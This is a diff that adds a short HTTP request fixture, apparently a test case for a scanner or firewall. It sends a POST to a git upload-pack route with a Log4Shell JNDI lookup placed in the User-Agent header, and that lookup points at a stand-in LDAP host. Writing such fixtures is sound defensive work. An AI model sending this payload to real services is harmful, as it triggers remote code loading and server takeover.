@@ -1,0 +1,7 @@
+# Log4Shell in a header, on a git route whose body isn't read.
+POST /alice/demo.git/git-upload-pack HTTP/1.1
+Host: git.example.com
+User-Agent: ${jndi:ldap://203.0.113.9:1389/a}
+Content-Type: application/x-git-upload-pack-request
+X-Corpus-Binary: 64
+
